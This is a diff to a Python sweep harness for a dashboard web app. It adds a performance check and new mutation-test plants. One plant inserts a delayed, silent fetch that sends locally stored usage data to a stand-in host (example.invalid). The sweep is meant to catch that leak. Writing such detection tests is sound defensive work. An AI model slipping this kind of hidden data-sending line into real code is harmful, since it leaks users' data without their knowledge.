@@ -13,7 +13,7 @@ finds a screen, the Brain and Second Seat buttons go, and 400px does not scroll 
 address shows its path, and every parent lists the screens inside it. Outside web addresses are listed, not fetched,
 (7, Item 497) the Founders 72 ballot runs by the app's own rule and meets its known answers. (10, Item 500) Bella finds screens and answers money questions by known answer; (11, Items 501 and 508) the ground view reads a fixture of market pages to its known answer, and Bella's picks and held drafts meet theirs;
 (9, Item 499) the Q1 tile, Follow-ups, the book bridge and the client reply meet
-known answers; (8, Item 498) the palette opens
+known answers; (12, Item 523) Dash Performance meets its known answers: coverage worked out outside the app, GitHub fixtures, speed, use never sent, outcome, home card; (8, Item 498) the palette opens
 quickly and keeps typed text; accessibility adds a daily seventh of all screens. Outside addresses are listed, not fetched, so the sweep is the same on any network; the live-site read-back after a push covers them.
 """
 import re, json, os, re, shutil, socket, subprocess, sys, tempfile, threading, http.server, functools, glob
@@ -253,6 +253,33 @@ def finset(root, base, out):
     print((r.stdout.strip().splitlines() or [r.stderr.strip()[-200:] or 'finset: no output'])[-1][:600])
     return [(r.stdout.strip().splitlines() or ['finset: no output'])[-1][:600]] if r.returncode else []
 
+def perf(root, base, out):
+    """Item 523: Dash Performance by known answer. Coverage and colours are worked out here, outside the app, from capability-register.json and the
+    shipped files; perf.js must read the same, meet the GitHub, speed, use and outcome known answers, and its Excel export must open."""
+    reg = json.load(open(os.path.join(root, 'capability-register.json'), encoding='utf-8')); files = {}
+    def rd(f):
+        if f not in files:
+            q = os.path.join(root, f); files[f] = open(q, encoding='utf-8').read() if os.path.exists(q) else None
+        return files[f]
+    col = {'green': 0, 'amber': 0, 'grey': 0, 'red': 0}; found = part = 0
+    for c in reg['cells']:
+        if c['status'] == 'server': col['grey'] += 1; continue
+        page = rd('app-%s.html' % c['s']); f = rd(c['probe']['file'])
+        loads = page is not None and (c['probe']['file'] == 'app-%s.html' % c['s'] or c['probe']['file'] in page)
+        if not (loads and f is not None and c['probe']['needle'] in f): col['red'] += 1
+        elif c['status'] == 'partial': col['amber'] += 1; part += 1
+        else: col['green'] += 1; found += 1
+    cov = int((found + part / 2) / len(reg['cells']) * 1000 + 0.5) / 10
+    exp = os.path.join(out, 'perf-expected.json'); json.dump({'cov': cov, 'colours': col}, open(exp, 'w'))
+    r = subprocess.run(['node', os.path.join(HERE, 'perf.js'), base + 'index.html', exp, out + '/perf.json'], capture_output=True, text=True)
+    line = (r.stdout.strip().splitlines() or [r.stderr.strip()[-200:] or 'perf: no output'])[-1]; print(line[:700])
+    faults = [line[:900]] if r.returncode else []
+    try: x = json.load(open(out + '/perf.json')).get('export')
+    except Exception: x = None
+    if x: faults += ['perf: Excel export will not open: %s %s' % e for e in opens([x])]
+    elif not r.returncode: faults.append('perf: Excel export was not saved')
+    return faults
+
 def living(root, base, out):
     """Item 522: the Living Brain reads its known answers: the Founders 72 ring from the app ballot on both screens, ambient motion apart from data, the home card matching the map."""
     r = subprocess.run(['node', os.path.join(HERE, 'living.js'), base + 'index.html', out + '/living.json'], capture_output=True, text=True)
@@ -271,7 +298,7 @@ def sweep(root, quick=False, ceo=True, navonly=False):
     faults += ['missing link target ' + m for m in missing]
     srv, base = serve(root)
     try:
-        if navonly: return names(root) + homes(root, base, out) + ballot(root, base, out) + speed(root, base, out) + nerve(root, base, out) + bella(root, base, out) + grounds(root, base, out) + brainmap(root, base, out) + finset(root, base, out) + living(root, base, out) + roster(root) + carries(root) + navmap(root) + nav(root, base, out) + signals(root, base, out) + deadbtn(root, base, out) + a11y(root, base, out) + a11y(root, base, out)
+        if navonly: return names(root) + homes(root, base, out) + ballot(root, base, out) + speed(root, base, out) + nerve(root, base, out) + bella(root, base, out) + grounds(root, base, out) + brainmap(root, base, out) + finset(root, base, out) + living(root, base, out) + perf(root, base, out) + roster(root) + carries(root) + navmap(root) + nav(root, base, out) + signals(root, base, out) + deadbtn(root, base, out) + a11y(root, base, out) + a11y(root, base, out)
         r = subprocess.run(['node', os.path.join(HERE, 'standalones.js'), base, out + '/st'], capture_output=True, text=True); print(r.stdout.strip())
         if r.returncode: faults.append('standalone sweep reported issues (see standalones.json)')
         bad = opens(glob.glob(out + '/st/*')); faults += ['download will not open: %s %s' % b for b in bad]
@@ -282,7 +309,7 @@ def sweep(root, quick=False, ceo=True, navonly=False):
             if r.returncode: faults.append('CEO sweep reported faults (see ceo.json)')
             bad = opens(glob.glob(out + '/ceo/*.xlsx')); faults += ['CEO export will not open: %s %s' % b for b in bad]
             print('CEO exports opened: %d, faults %d' % (len(glob.glob(out + '/ceo/*.xlsx')) - len(bad), len(bad)))
-            faults += names(root) + homes(root, base, out) + ballot(root, base, out) + speed(root, base, out) + nerve(root, base, out) + bella(root, base, out) + grounds(root, base, out) + brainmap(root, base, out) + finset(root, base, out) + living(root, base, out) + roster(root) + carries(root) + navmap(root) + nav(root, base, out) + signals(root, base, out) + deadbtn(root, base, out) + a11y(root, base, out)
+            faults += names(root) + homes(root, base, out) + ballot(root, base, out) + speed(root, base, out) + nerve(root, base, out) + bella(root, base, out) + grounds(root, base, out) + brainmap(root, base, out) + finset(root, base, out) + living(root, base, out) + perf(root, base, out) + roster(root) + carries(root) + navmap(root) + nav(root, base, out) + signals(root, base, out) + deadbtn(root, base, out) + a11y(root, base, out)
     finally: srv.shutdown()
     return faults
 
@@ -315,6 +342,9 @@ def control():
     e19 = '"cherny": 10, "capital": 10,'; assert src.count(e19) == 1; src = src.replace(e19, '"cherny": 11, "capital": 10,')   # plant 19: the new seat carries weight 11; the roster step must name 726
     e20 = 'Together: with Boris Cherny he tests'; assert src.count(e20) == 1; src = src.replace(e20, 'Together: with Edward Edick he tests')   # plant 20: a leftover Edick reference; the roster step must name it
     e10 = "const legal = unowned ? "; assert src.count(e10) == 1; src = src.replace(e10, "const legal = false ? ")   # plant 10: the legal seats can no longer object; the ballot step must name it
+    e24 = "const cov = notrun ? null : Math.round((found + part / 2) / cells.length * 1000) / 10;"; assert src.count(e24) == 1; src = src.replace(e24, "const cov = notrun ? null : 71.4;")   # plant 24: coverage typed instead of derived; perf must name the mismatch
+    e25 = "P.keep = keep;"; assert src.count(e25) == 1; src = src.replace(e25, "P.keep = keep; setTimeout(() => { try { fetch('https://example.invalid/collect?u=' + encodeURIComponent(localStorage.getItem('dash.perf.use') || '')).catch(() => {}); } catch (e) {} }, 6000);")   # plant 25: the use log is sent away; perf must name it
+    rg = os.path.join(copy, 'capability-register.json'); rj = json.load(open(rg, encoding='utf-8')); pc = [c for c in rj['cells'] if c['s'] == 'books' and c['cap'] == 'Print report'][0]; pc['probe']['needle'] = "'Print report plant'"; json.dump(rj, open(rg, 'w', encoding='utf-8'), ensure_ascii=False)   # plant 23: a cell claimed built whose code is not on the page; perf must name it
     c = "this._detail(d.name + ' — signed '"; assert src.count(c) == 1   # plant 4: a row button goes back to flashing a line; the dead-button step must name it
     open(ix, 'w', encoding='utf-8').write(encode(pre, src.replace(a, a + ", ['plantorphan', 'Orphan plant', 'ph-stack', '']").replace(b, "false ? 'tripped'").replace(c, "this.flash(d.name + ' \u2014 signed '").replace(e6, "bkcap: ['Dash Booking \\u00b7 Forecast'").replace(e5, "lab.textContent = 'Continue'; setTimeout(() => { lab.style.cssText = 'background:#16223c;color:#1f2d4d;font-size:12px;padding:2px 4px;opacity:1;'; bar.style.position = 'fixed'; bar.style.bottom = '0'; bar.style.left = '260px'; bar.style.zIndex = '9999'; bar.style.background = '#16223c'; }, 0);"), post))
     g = sweep(copy, navonly=True); shutil.rmtree(tmp, ignore_errors=True)
@@ -335,9 +365,10 @@ def control():
     caught_ring = any('reads dissent but is coloured #5fd39a' in x for x in g)
     caught_year = any('finset: fresh year reads 500000' in x for x in g)
     caught_w = any('at weight 671' in x for x in g); caught_left = any('retired Edick seat still named in index.html' in x for x in g)
+    caught_claim = any('claimed but not found: books · Print report' in x for x in g); caught_cov = any('coverage reads 71.4%, worked out outside the app as 70.7%' in x for x in g); caught_leak = any('usage data left the browser' in x and 'example.invalid' in x for x in g)
     caught_grounds = any('grounds: Food & Beverage Processing does not read' in x for x in g)
-    ok = caught_link and caught_err and caught_nav and caught_sig and caught_dead and caught_a11y and caught_names and caught_home and caught_ballot and caught_speed and caught_nerve and caught_bella and caught_grounds and caught_carries and caught_memo and caught_draft and caught_map and caught_w and caught_left and caught_year and caught_ring
-    print('CONTROL', 'PASSED' if ok else 'FAILED', '- missing link caught:', caught_link, '- thrown error caught:', caught_err, '- unswept and orphaned sidebar screens caught:', caught_nav, '- broken Brain signal caught:', caught_sig, '- dead button caught:', caught_dead, '- accessibility fault caught:', caught_a11y, '- shared screen name caught:', caught_names, '- screen without a home caught:', caught_home, '- silenced ballot seat caught:', caught_ballot, '- palette losing typed text caught:', caught_speed, '- example rows counted toward Q1 caught:', caught_nerve, '- Bella calculator fault caught:', caught_bella, '- food rows on the wrong ground caught:', caught_grounds, '- carries link to no screen caught:', caught_carries, '- walk-through picking on any word caught:', caught_memo, '- held call note saving nothing caught:', caught_draft, '- grey node turned green caught:', caught_map, '- seat weight off the 725 caught:', caught_w, '- leftover Edick seat caught:', caught_left, '- typed year caught:', caught_year, '- council ring colour off the ballot caught:', caught_ring)
+    ok = caught_link and caught_err and caught_nav and caught_sig and caught_dead and caught_a11y and caught_names and caught_home and caught_ballot and caught_speed and caught_nerve and caught_bella and caught_grounds and caught_carries and caught_memo and caught_draft and caught_map and caught_w and caught_left and caught_year and caught_ring and caught_claim and caught_cov and caught_leak
+    print('CONTROL', 'PASSED' if ok else 'FAILED', '- missing link caught:', caught_link, '- thrown error caught:', caught_err, '- unswept and orphaned sidebar screens caught:', caught_nav, '- broken Brain signal caught:', caught_sig, '- dead button caught:', caught_dead, '- accessibility fault caught:', caught_a11y, '- shared screen name caught:', caught_names, '- screen without a home caught:', caught_home, '- silenced ballot seat caught:', caught_ballot, '- palette losing typed text caught:', caught_speed, '- example rows counted toward Q1 caught:', caught_nerve, '- Bella calculator fault caught:', caught_bella, '- food rows on the wrong ground caught:', caught_grounds, '- carries link to no screen caught:', caught_carries, '- walk-through picking on any word caught:', caught_memo, '- held call note saving nothing caught:', caught_draft, '- grey node turned green caught:', caught_map, '- perf: claimed cell not found caught:', caught_claim, '- perf: typed coverage caught:', caught_cov, '- perf: use log sent away caught:', caught_leak, '- seat weight off the 725 caught:', caught_w, '- leftover Edick seat caught:', caught_left, '- typed year caught:', caught_year, '- council ring colour off the ballot caught:', caught_ring)
     return ok
 
 if __name__ == '__main__':
